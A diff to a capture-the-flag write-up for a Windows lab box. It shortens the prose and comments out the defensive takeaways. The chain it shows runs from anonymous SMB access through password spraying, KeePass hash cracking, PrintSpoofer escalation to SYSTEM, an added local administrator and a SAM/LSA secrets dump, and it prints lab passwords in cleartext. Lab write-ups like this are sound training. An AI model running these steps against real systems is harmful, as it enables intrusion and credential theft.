@@ -7,9 +7,9 @@ description: "Anonymous HR share, an onboarding email with the temporary passwor
 
 ## Description
 
-Standalone Windows box, no domain, no starting credentials — just an SMB service that answers
-null sessions. `WIN-0MTGMLVOBBO` (`10.1.49.67`, Windows Server 2022 Build 20348) hosts an
-SMB file server *and* a SQL Server 2025 Express instance, and the path goes through both.
+Standalone Windows box, no domain, no starting creds — just smb that answers null sessions.
+`WIN-0MTGMLVOBBO` (`10.1.49.67`, Windows Server 2022 Build 20348) runs the file server and
+SQL Server 2025 Express on the same host.
 
 ```text
 anonymous session ──▶ HR share ──▶ employees.eml ──▶ MegaCorp2026!
@@ -52,8 +52,7 @@ SMB  10.1.49.67  445  WIN-0MTGMLVOBBO  IT
 
 ![](/assets/img/hacksmarter/newhire/01.webp)
 
-`HR` is world-readable and `IT` is visible but not readable — the shape of the puzzle is
-already clear.
+`HR` is world-readable, `IT` is visible but not readable.
 
 ```shell
 ┌──(n16hth4wk㉿n16hth4wk-sec)-[~/Documents/HackSmarter/New-Hire]
@@ -91,7 +90,7 @@ Accounts for new employees have been set up, temporary password is MegaCorp2026!
 They will have to change the password once they login.
 ```
 
-One password, "must be changed on first login", sitting in an anonymously readable share.
+one password, "change on first login", in a share anyone can read.
 
 Enumerate the accounts a null session will give up, then spray:
 
@@ -120,8 +119,7 @@ SMB  10.1.49.67  445  WIN-0MTGMLVOBBO  [-] WIN-0MTGMLVOBBO\sysadmin:MegaCorp2026
 
 ![](/assets/img/hacksmarter/newhire/05.webp)
 
-Two hires who never rotated the temporary password. Now the interesting question: which of
-them can reach `IT`?
+two hires who never rotated it. which one can read `IT`?
 
 ```shell
 ┌──(n16hth4wk㉿n16hth4wk-sec)-[~/Documents/HackSmarter/New-Hire]
@@ -141,8 +139,8 @@ SMB  10.1.49.67  445  WIN-0MTGMLVOBBO  IT
 
 ![](/assets/img/hacksmarter/newhire/07.webp)
 
-`tim.torner` reads `IT`; `jose.castillo` sees the share and gets a denial. Same password, same
-"new employee" group — different ACL. That one distinction is the whole escalation.
+`tim.torner` reads `IT`, `jose.castillo` doesn't. same password, different acl — that's the whole
+escalation.
 
 ## KeePass in the IT share
 
@@ -171,7 +169,7 @@ drw-rw-rw-          0  Sun Aug 30 20:26:19 2026 ..
 
 ![](/assets/img/hacksmarter/newhire/08.webp)
 
-`Database.kdb` is a KeePass vault. `keepass2john` + hashcat, mode `13400`:
+`Database.kdb` is a keepass vault. keepass2john + hashcat 13400:
 
 ```shell
 ┌──(n16hth4wk㉿n16hth4wk-sec)-[~/Documents/HackSmarter/New-Hire/IT]
@@ -187,11 +185,11 @@ $keepass$*1*600000*0*0d9870a69b6e6425d3168155477ba307*c80096d4bd375da8698c040bf8
 
 ![](/assets/img/hacksmarter/newhire/09.webp)
 
-One word, from `rockyou.txt`, six seconds at 123 H/s — `princess`:
+cracked it to `princess`.
 
 ![](/assets/img/hacksmarter/newhire/10.webp)
 
-Three entries, and the vault is only as strong as its password:
+three entries:
 
 ```text
 Group      Title         Username       Password
@@ -322,8 +320,7 @@ SeIncreaseWorkingSetPrivilege Increase a process working set            Disabled
 
 ![](/assets/img/hacksmarter/newhire/18.webp)
 
-`SeImpersonatePrivilege` on a service account is the classic potato setup. `PrintSpoofer64.exe`
-was already in `C:\Users\Public`:
+seimpersonate on a service account. PrintSpoofer64.exe was already in `C:\Users\Public`:
 
 ```powershell
 PS C:\Users\public> .\PrintSpoofer64.exe -i -cmd "whoami"
@@ -335,8 +332,7 @@ nt authority\system
 
 ![](/assets/img/hacksmarter/newhire/19.webp)
 
-SYSTEM is nice, but it's local. Adding `fred.green` to `Administrators` is the durable,
-reportable outcome — it survives reboots and the analyst's own tooling:
+added `fred.green` to administrators:
 
 ```powershell
 PS C:\Users\public> .\PrintSpoofer64.exe -i -cmd "net localgroup Administrators fred.green /add"
@@ -348,7 +344,7 @@ The command completed successfully.
 
 ![](/assets/img/hacksmarter/newhire/20.webp)
 
-And a SYSTEM shell through the same tool, for good measure:
+and a system shell through the same tool:
 
 ```powershell
 PS C:\Users\public> .\PrintSpoofer64.exe -i -cmd "c:\users\fred.green\rain.exe"
@@ -362,7 +358,7 @@ nt authority\system
 
 ### Harvesting what's left
 
-With Administrator rights in hand, the local SAM and LSA secrets come out in one command:
+with admin rights, sam + lsa secrets:
 
 ```shell
 ┌──(n16hth4wk㉿n16hth4wk-sec)-[~/Documents/HackSmarter/New-Hire]
@@ -388,12 +384,11 @@ sysadmin:RRxcgEJSpZPnQAR90
 
 ![](/assets/img/hacksmarter/newhire/22.webp)
 
-The LSA secret `$MSSQL_SQLEXPRESS` stores the SQL Server service account password in
-cleartext: `sysadmin:RRxcgEJSpZPnQAR90`.
+`$MSSQL_SQLEXPRESS` gives the sql service account password in cleartext:
+`sysadmin:RRxcgEJSpZPnQAR90`. tim and jose still have identical hashes — same temp password,
+never changed.
 
-Note the hashes for `tim.torner` and `jose.castillo` are identical — the same temporary
-password, still in place, on two accounts.
-
+<!--
 ## Takeaways
 
 - **Anonymous SMB is still a foothold in 2026.** A null session got a share listing, and the
@@ -415,3 +410,4 @@ password, still in place, on two accounts.
   authentication, any account that reaches the box can connect and try to impersonate. Combined
   with `SeImpersonatePrivilege` on the SQL service account, the box went to SYSTEM without a
   single memory-corruption bug.
+  -->
